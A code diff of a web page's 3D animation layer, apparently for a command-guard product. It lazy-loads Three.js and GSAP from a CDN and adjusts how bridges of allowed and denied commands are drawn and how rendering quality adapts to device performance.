@@ -766,11 +809,8 @@ document.fonts.ready.then(() => { measure(); wind(); });
 show(judge('', 'worker'));
 }
 </script>
-<script src="https://cdn.jsdelivr.net/npm/three@0.160.1/build/three.min.js"></script>
-<script src="https://cdn.jsdelivr.net/npm/gsap@3.12.5/dist/gsap.min.js"></script>
-<script src="https://cdn.jsdelivr.net/npm/gsap@3.12.5/dist/ScrollTrigger.min.js"></script>
 <script>
-{
+window.heimdall.scene = () => {
 /* The 3D layer. Pattern: layered separation from the web3d-integration-patterns skill.
    Three.js owns the scene. GSAP owns the camera and the one-off beats. The frame loop owns wind, words, shards and the head.
    No property has two owners. The page text stays in the DOM, and the drawn version stays as the fallback. */
@@ -891,18 +931,19 @@ const start = () => {
 
   /* ---- Bifrost: three bridges of light with commands on them ---- */
   const time = {value: 0}, fade = {value: 1};
-  const P = (i, u, out) => { const f = 1 - Math.pow(1 - Math.min(1, Math.max(0, u)), 2.2), w = u * 7.4 - time.value * 1.1 + i * .45, a = Math.min(1, u * 4) * .2; out.set(-.62 - 8.2 * u, 3.1 - i * .13 + (1.02 - i * .6 - 3.1 + i * .13) * f + a * (Math.sin(w) + .4 * Math.sin(w * 1.9 + 1.2)), -.15 + 1.9 * u + .12 * Math.sin(w * .8)); return out; };
+  const P = (i, u, out) => { const f = 1 - Math.pow(1 - Math.min(1, Math.max(0, u)), 2.2), w = u * 7.4 - time.value * 1.1 + i * .45, a = Math.min(1, u * 4) * .2; out.set(-.62 - 8.2 * u, 3.1 - i * .13 + (1.02 - drop - i * .6 - 3.1 + i * .13) * f + a * (Math.sin(w) + .4 * Math.sin(w * 1.9 + 1.2)), -.15 + 1.9 * u + .12 * Math.sin(w * .8)); return out; };
+  let drop = 0;
   const half = u => .1 + .15 * Math.min(1, Math.max(0, u) * 5), tilt = (i, u) => .75 * Math.sin(u * 7.4 - time.value * 1.1 + i * .45 + .9);
   const bandMat = n => new T.ShaderMaterial({side: T.DoubleSide, transparent: true, uniforms: {t: time, fade, c: {value: C[n]}, lo: {value: C[n + '-lo']}, hi: {value: C[n + '-hi']}},
     vertexShader: 'varying vec2 q;varying vec3 w;void main(){q=uv;w=normalMatrix*normal;gl_Position=projectionMatrix*modelViewMatrix*vec4(position,1.);}',
-    fragmentShader: `varying vec2 q;varying vec3 w;uniform float t,fade;uniform vec3 c,lo,hi;void main(){vec3 n=normalize(w);if(n.z<0.)n=-n;float l=dot(n,normalize(vec3(-.35,.75,.55)));vec3 k=l>.5?mix(c,hi,clamp((l-.5)*2.1,0.,1.)):mix(lo,c,clamp(l*2.,0.,1.));float e=abs(q.y-.5)*2.,s=fract(q.x*19.+t*.42-e*.42);float a=fwidth(q.x*19.)*1.6;k=mix(k,lo*.7,(1.-smoothstep(a,a*2.,min(s,1.-s)))*.75);k=mix(k,hi*1.25,smoothstep(.9,.94,e));gl_FragColor=vec4(k,fade*smoothstep(0.,.03,q.x));\n#include <colorspace_fragment>\n}`});
+    fragmentShader: `varying vec2 q;varying vec3 w;uniform float t,fade;uniform vec3 c,lo,hi;void main(){vec3 n=normalize(w);if(n.z<0.)n=-n;float l=dot(n,normalize(vec3(-.35,.75,.55)));vec3 k=l>.5?mix(c,hi,clamp((l-.5)*2.1,0.,1.)):mix(lo,c,clamp(l*2.,0.,1.));float e=abs(q.y-.5)*2.,s=fract(q.x*26.+t*.42-e*.42);float a=fwidth(q.x*26.)*1.6;k=mix(k,lo*.7,(1.-smoothstep(a,a*2.,min(s,1.-s)))*.75);k=mix(k,hi*1.25,smoothstep(.9,.94,e));gl_FragColor=vec4(k,fade*smoothstep(0.,.02,q.x));\n#include <colorspace_fragment>\n}`});
   const strip = (seg, mat, order) => { const g = new T.PlaneGeometry(1, 1, seg, 1); g.attributes.position.setUsage(T.DynamicDrawUsage); const m = new T.Mesh(g, mat); m.frustumCulled = false; m.renderOrder = order; scene.add(m); return m; };
   const a3 = V(0, 0, 0), a4 = V(0, 0, 0), a5 = V(0, 0, 0), LEN = 9.1;
   const lay = (mesh, i, u0, u1, h, lift) => { const p = mesh.geometry.attributes.position, nn = mesh.geometry.attributes.normal, seg = p.count / 2 - 1; for (let k = 0; k <= seg; k++) { const u = u0 + (u1 - u0) * k / seg, r = tilt(i, u), s = h || half(u), cy = Math.cos(r) * s, cz = Math.sin(r) * s; P(i, u, a3); p.setXYZ(k, a3.x, a3.y + cy, a3.z + cz + lift); p.setXYZ(k + seg + 1, a3.x, a3.y - cy, a3.z - cz + lift); if (!lift) { P(i, u + .01, a4).sub(a3); a5.set(0, cy, cz).cross(a4).normalize(); nn.setXYZ(k, a5.x, a5.y, a5.z); nn.setXYZ(k + seg + 1, a5.x, a5.y, a5.z); } } p.needsUpdate = nn.needsUpdate = true; };
   const face = getComputedStyle(root).getPropertyValue('--mono');
   const textMap = (s, color) => { const c = document.createElement('canvas'), g = c.getContext('2d'), f = `600 72px ${face}`; g.font = f; c.width = Math.ceil(g.measureText(s).width) + 24; c.height = 104; g.font = f; g.fillStyle = color; g.textBaseline = 'middle'; g.fillText(s, 12, 54); const t = new T.CanvasTexture(c); t.colorSpace = T.SRGBColorSpace; t.anisotropy = 4; return {t, ratio: c.width / c.height}; };
   const css = c => '#' + c.getHexString();
-  const lanes = ['madder', 'woad', 'linen'].map((n, i) => ({mesh: strip(110, bandMat(n), 1), i, text: css(n === 'linen' ? C.ink : C['linen-hi']), ...bus.lanes[i], n: 0, u: [.36, .2, .6][i], hold: 0}));
+  const lanes = ['madder', 'woad', 'linen'].map((n, i) => ({mesh: strip(140, bandMat(n), 1), i, text: css(n === 'linen' ? C.ink : C['linen-hi']), ...bus.lanes[i], n: 0, u: (innerWidth < 700 ? [.2, .12, .3] : [.36, .2, .6])[i], hold: 0}));
   lanes.forEach(b => { b.word = strip(30, new T.MeshBasicMaterial({transparent: true, depthWrite: false, toneMapped: false, fog: false, side: T.DoubleSide}), 2); });
   const load = b => { const m = textMap(b.cmds[b.n], b.text); b.word.material.map?.dispose(); b.word.material.map = m.t; b.word.material.needsUpdate = true; b.du = .27 * m.ratio / LEN; };
 
@@ -931,27 +972,27 @@ const start = () => {
   bus.on(r => { G.to(beat, {lid: r.v === 'allow' ? .32 : 1, duration: .25}); if (r.v === 'allow') pass(r); });
 
   /* ---- camera poses ---- */
-  let solo = true, W = 0, H = 0, seen = true, dirty = true, trigger = null;
+  let top = wideQ.matches ? 1.75 : 1.5, pace = 16, solo = true, W = 0, H = 0, seen = true, dirty = true, trigger = null;
   const cam = {x: 0, y: 0, z: 0, tx: 0, ty: 0, tz: 0}, look = {x: 0, y: 0};
   const live = () => bus.playing() && !stillQ.matches;
   const poses = () => { const k = W / H, tall = k < 1.1, d = tall ? Math.max(10.4, 3.5 / (.63 * k)) : Math.max(10.1, 10.1 * 1.5 / k); return {
-    hero: tall ? {x: -.7, y: 1.9, z: d, tx: k < .9 ? -.35 : -1.1, ty: 2.95, tz: 0} : {x: -1.3, y: 1.55, z: d, tx: -Math.min(3, d * .315 * k - 2.6), ty: 3.02, tz: 0},
+    hero: tall ? {x: -.7, y: 1.9, z: d, tx: k < .9 ? -.62 : -1.1, ty: 2.95, tz: 0} : {x: -1.3, y: 1.55, z: d, tx: -Math.min(3, d * .315 * k - 2.6), ty: 3.02, tz: 0},
     close: {x: -1.1, y: 3.55, z: 4.5, tx: -.15 - .25 * 4.5 * .63 * k, ty: 3.74, tz: 0} }; };
   const route = () => { trigger?.scrollTrigger?.kill(); trigger?.kill(); trigger = null; const p = poses(); Object.assign(cam, p.hero); fade.value = 1;
     if (!solo) { trigger = G.timeline({scrollTrigger: {trigger: '#guard', start: 'top bottom', end: 'top 72px', scrub: 1, onUpdate: () => { dirty = true; }}}); trigger.fromTo(cam, p.hero, {...p.close, ease: 'power1.inOut', duration: 1, immediateRender: false}).fromTo(fade, {value: 1}, {value: 0, duration: .5, immediateRender: false}, .15); } };
-  const size = () => { solo = !wideQ.matches || stillQ.matches; root.classList.toggle('solo', solo); one('#glbox').style.height = solo ? one('#top').offsetHeight + 'px' : ''; const r = cv.getBoundingClientRect(), w = Math.round(r.width), h = Math.round(r.height); if (!w || !h || (w === W && h === H)) return; W = w; H = h; renderer.setPixelRatio(Math.min(devicePixelRatio || 1, 1.75)); renderer.setSize(W, H, false); camera.aspect = W / H; camera.updateProjectionMatrix(); route(); dirty = true; };
+  const size = () => { solo = !wideQ.matches || stillQ.matches; root.classList.toggle('solo', solo); one('#glbox').style.height = solo ? one('#top').offsetHeight + 'px' : ''; const r = cv.getBoundingClientRect(), w = Math.round(r.width), h = Math.round(r.height); if (!w || !h || (w === W && h === H)) return; W = w; H = h; renderer.setPixelRatio(Math.min(devicePixelRatio || 1, top)); renderer.setSize(W, H, false); drop = W < 1001 && W / H > 2 ? .62 : 0; camera.aspect = W / H; camera.updateProjectionMatrix(); route(); dirty = true; };
 
   /* ---- the frame loop ---- */
   const mouse = {x: 0, y: 0};
   addEventListener('pointermove', e => { mouse.x = e.clientX / innerWidth * 2 - 1; mouse.y = e.clientY / innerHeight * 2 - 1; }, {passive: true});
   const word = (b, dt) => {
     const deny = b.calls[b.n] === 'deny', stop = .1; b.tu = b.u + b.du;
-    if (dt) { if (deny && b.u <= stop) { if (!b.hold && fade.value > .6) { const u = b.u, du = b.du; G.killTweensOf(beat, 'flare'); G.to(beat, {flare: .9, duration: .1}); bus.zap({time: .5, eyes: eyeAt, to: k => { const q = cv.getBoundingClientRect(); P(b.i, u + du * k, a5).project(camera); return {x: q.left + (a5.x + 1) / 2 * q.width, y: q.top + (1 - a5.y) / 2 * q.height}; }}); } b.hold += dt; if (b.hold > .45) { for (let k = 0; k < 9; k++) { P(b.i, b.u + b.du * k / 8, a3); burst(a3, 11, V(.12, .1, .05), V(-.9, .8, .5)); } flare(false); bus.note(b.cmds[b.n], 'deny'); b.n = (b.n + 1) % b.cmds.length; load(b); b.u = 1.02 + Math.random() * .15; b.hold = 0; } } else { const was = b.u; b.u -= dt * .085; if (!deny && was > .06 && b.u <= .06) bus.note(b.cmds[b.n], 'allow'); if (b.u + b.du < 0) { b.n = (b.n + 1) % b.cmds.length; load(b); b.u = 1.02 + Math.random() * .15; } } }
+    if (dt) { if (deny && b.u <= stop) { if (!b.hold && fade.value > .6) { const u = b.u, du = b.du; G.killTweensOf(beat, 'flare'); G.to(beat, {flare: .9, duration: .1}); bus.zap({time: .5, eyes: eyeAt, to: k => { const q = cv.getBoundingClientRect(); P(b.i, u + du * k, a5).project(camera); return {x: q.left + (a5.x + 1) / 2 * q.width, y: q.top + (1 - a5.y) / 2 * q.height}; }}); } b.hold += dt; if (b.hold > .45) { for (let k = 0; k < 9; k++) { P(b.i, b.u + b.du * k / 8, a3); burst(a3, 11, V(.12, .1, .05), V(-.9, .8, .5)); } flare(false); bus.note(b.cmds[b.n], 'deny'); b.n = (b.n + 1) % b.cmds.length; load(b); b.u = (W / H > 1.9 ? 1.3 : W / H < 1.1 ? .5 : 1.05) + Math.random() * .12; b.hold = 0; } } else { const was = b.u; b.u -= dt * .085; if (!deny && was > .06 && b.u <= .06) bus.note(b.cmds[b.n], 'allow'); if (b.u + b.du < 0) { b.n = (b.n + 1) % b.cmds.length; load(b); b.u = (W / H > 1.9 ? 1.3 : W / H < 1.1 ? .5 : 1.05) + Math.random() * .12; } } }
     lay(b.word, b.i, b.u + b.du, b.u, .135, .02); b.word.material.opacity = fade.value * Math.min(1, Math.max(0, (b.u + b.du * .4) / .1)); b.word.visible = fade.value > .01; b.mesh.visible = fade.value > .01;
   };
   const draw = dt => {
     time.value += dt; const t = time.value;
-    lanes.forEach(b => { if (fade.value > .01) lay(b.mesh, b.i, 0, 1.06, 0, 0); word(b, dt); });
+    lanes.forEach(b => { if (fade.value > .01) lay(b.mesh, b.i, 0, 1.45, 0, 0); word(b, dt); });
     const cp = cloak.attributes.position; for (let k = 0; k < sway.length; k++) { const s = sway[k]; if (s > .002) { cp.array[k * 3] = base[k * 3] - s * (.16 + .1 * Math.sin(t * 1.4 + base[k * 3 + 2] * 3)); cp.array[k * 3 + 2] = base[k * 3 + 2] - s * (.1 + .12 * Math.sin(t * 1.1 + base[k * 3] * 2.6)); } } cp.needsUpdate = true;
     gate.rotation.z += dt * .035 * beat.spin;
     const near = 1 - fade.value, typing = document.activeElement?.id === 'cmd', gx = typing || beat.aim > .1 ? -1 : mouse.x, gy = typing || beat.aim > .1 ? .15 : mouse.y;
@@ -962,7 +1003,7 @@ const start = () => {
     camera.position.set(cam.x + (solo ? 0 : mouse.x * .1), cam.y, cam.z); camera.lookAt(cam.tx, cam.ty, cam.tz); renderer.render(scene, camera);
   };
   G.ticker.lagSmoothing(200, 33);
-  G.ticker.add((_, ms) => { if (!seen || one('#home').hidden) return; if (live()) draw(Math.min(.05, ms / 1000)); else if (dirty) draw(0); dirty = false; });
+  G.ticker.add((_, ms) => { if (!seen || one('#home').hidden) return; if (live()) { draw(Math.min(.05, ms / 1000)); pace += (Math.min(ms, 100) - pace) * .03; if (pace > 34 && top > 1) { top = Math.max(1, top - .25); pace = 16; renderer.setPixelRatio(Math.min(devicePixelRatio || 1, top)); renderer.setSize(W, H, false); } } else if (dirty) draw(0); dirty = false; });
   new IntersectionObserver(([e]) => { seen = e.isIntersecting; dirty = true; }).observe(one('#stage'));
   new ResizeObserver(size).observe(one('#top')); new ResizeObserver(size).observe(cv);
   bus.onPlay(() => { dirty = true; });
@@ -975,6 +1016,12 @@ const start = () => {
   });
 };
 if (ctx) start();
+};
+{
+const net = navigator.connection || {}, light = net.saveData || /2g$/.test(net.effectiveType || '') || (navigator.deviceMemory || 8) < 2;
+const add = path => new Promise((ok, no) => { const s = document.createElement('script'); s.src = 'https://cdn.jsdelivr.net/npm/' + path; s.onload = ok; s.onerror = no; document.head.append(s); });
+const go = () => Promise.all([add('three@0.160.1/build/three.min.js'), add('gsap@3.12.5/dist/gsap.min.js')]).then(() => add('gsap@3.12.5/dist/ScrollTrigger.min.js')).then(() => window.heimdall.scene(), () => {});
+if (!light) { if (document.readyState === 'complete') go(); else addEventListener('load', go); }
 }
 </script>
 </body>
